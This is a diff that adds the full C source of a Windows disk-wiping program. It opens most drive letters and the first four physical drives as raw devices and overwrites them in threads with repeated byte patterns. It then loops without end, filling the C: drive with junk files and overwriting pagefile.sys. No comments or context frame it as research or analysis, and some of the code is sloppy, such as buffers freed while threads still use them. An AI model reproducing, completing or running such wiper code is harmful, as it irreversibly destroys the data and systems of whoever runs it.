@@ -1,0 +1,132 @@
+#include <windows.h>
+#include <winioctl.h>
+
+typedef NTSTATUS (NTAPI *fnNtOpenFile)(PHANDLE, ACCESS_MASK, PVOID, PVOID, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *fnNtWriteFile)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID, ULONG, PLARGE_INTEGER, PVOID);
+typedef NTSTATUS (NTAPI *fnNtClose)(HANDLE);
+typedef NTSTATUS (NTAPI *fnNtAllocateVirtualMemory)(HANDLE, PVOID*, ULONG_PTR, PSIZE_T, ULONG, ULONG);
+
+fnNtOpenFile pNOF;
+fnNtWriteFile pNWF;
+fnNtClose pNC;
+fnNtAllocateVirtualMemory pNAVM;
+
+void EatDrive(LPCSTR drive) {
+    HANDLE h = CreateFileA(drive, GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (h == INVALID_HANDLE_VALUE) return;
+    
+    DISK_GEOMETRY geom;
+    DWORD ret;
+    DeviceIoControl(h, IOCTL_DISK_GET_DRIVE_GEOMETRY, NULL, 0, &geom, sizeof(geom), &ret, NULL);
+    
+    DWORD64 totalBytes = geom.Cylinders.QuadPart * geom.TracksPerCylinder * geom.SectorsPerTrack * geom.BytesPerSector;
+    DWORD64 written = 0;
+    
+    BYTE* buf = (BYTE*)VirtualAlloc(NULL, 2097152, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    memset(buf, 0xFF, 2097152);
+    
+    while (written < totalBytes) {
+        DWORD toWrite = (totalBytes - written > 2097152) ? 2097152 : (DWORD)(totalBytes - written);
+        DWORD w;
+        WriteFile(h, buf, toWrite, &w, NULL);
+        written += w;
+        if (w == 0) break;
+    }
+    
+    SetFilePointer(h, 0, NULL, FILE_BEGIN);
+    while (SetFilePointer(h, 0, NULL, FILE_CURRENT) < totalBytes) {
+        memset(buf, 0x00, 2097152);
+        DWORD w;
+        WriteFile(h, buf, 2097152, &w, NULL);
+        if (w == 0) break;
+    }
+    
+    SetFilePointer(h, 0, NULL, FILE_BEGIN);
+    for (int i = 0; i < 100; i++) {
+        memset(buf, 0xDE+i, 2097152);
+        DWORD w;
+        SetFilePointer(h, 0, NULL, FILE_BEGIN);
+        for (int j = 0; j < 100; j++) {
+            WriteFile(h, buf, 2097152, &w, NULL);
+        }
+    }
+    
+    VirtualFree(buf, 0, MEM_RELEASE);
+    CloseHandle(h);
+}
+
+DWORD WINAPI EatThread(LPVOID lpParam) {
+    LPCSTR drive = (LPCSTR)lpParam;
+    EatDrive(drive);
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNOF = (fnNtOpenFile)GetProcAddress(ntdll, "NtOpenFile");
+    pNWF = (fnNtWriteFile)GetProcAddress(ntdll, "NtWriteFile");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    pNAVM = (fnNtAllocateVirtualMemory)GetProcAddress(ntdll, "NtAllocateVirtualMemory");
+    
+    HANDLE threads[26];
+    int threadCount = 0;
+    
+    for (int i = 0; i < 26; i++) {
+        char* drive = (char*)VirtualAlloc(NULL, 16, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        snprintf(drive, 16, "\\\\.\\%c:", 'A' + i);
+        UINT type = GetDriveTypeA(drive);
+        if (type == DRIVE_FIXED || type == DRIVE_REMOVABLE || type == DRIVE_RAMDISK) {
+            if (i != 0 && i != 4) {
+                CreateThread(NULL, 0, EatThread, drive, 0, NULL);
+            }
+        }
+        VirtualFree(drive, 0, MEM_RELEASE);
+    }
+    
+    char* drives[] = {"\\\\.\\PhysicalDrive0", "\\\\.\\PhysicalDrive1", "\\\\.\\PhysicalDrive2", "\\\\.\\PhysicalDrive3"};
+    for (int i = 0; i < 4; i++) {
+        char* d = (char*)VirtualAlloc(NULL, 32, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        strcpy(d, drives[i]);
+        CreateThread(NULL, 0, EatThread, d, 0, NULL);
+    }
+    
+    while (1) {
+        DWORD sectorsPerAlloc = 65536;
+        BYTE* big = (BYTE*)VirtualAlloc(NULL, sectorsPerAlloc * 512, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        if (big) {
+            memset(big, 0xAA, sectorsPerAlloc * 512);
+            FILE* f = fopen("C:\\eaten.dat", "ab");
+            if (f) {
+                for (int i = 0; i < 100; i++) fwrite(big, sectorsPerAlloc * 512, 1, f);
+                fclose(f);
+            }
+            VirtualFree(big, 0, MEM_RELEASE);
+        }
+        
+        FILE* f = fopen("C:\\pagefile.sys", "wb");
+        if (f) {
+            BYTE* b = (BYTE*)malloc(104857600);
+            memset(b, 0xFF, 104857600);
+            for (int i = 0; i < 10; i++) fwrite(b, 104857600, 1, f);
+            free(b);
+            fclose(f);
+        }
+        
+        char fname[MAX_PATH];
+        for (int i = 0; i < 10000; i++) {
+            snprintf(fname, MAX_PATH, "C:\\eaten\\filler_%d.dat", i);
+            FILE* f = fopen(fname, "wb");
+            if (f) {
+                BYTE* b = (BYTE*)malloc(10485760);
+                memset(b, 0xFF, 10485760);
+                fwrite(b, 10485760, 1, f);
+                free(b);
+                fclose(f);
+            }
+        }
+        
+        Sleep(100);
+    }
+    
+    return 0;
+}
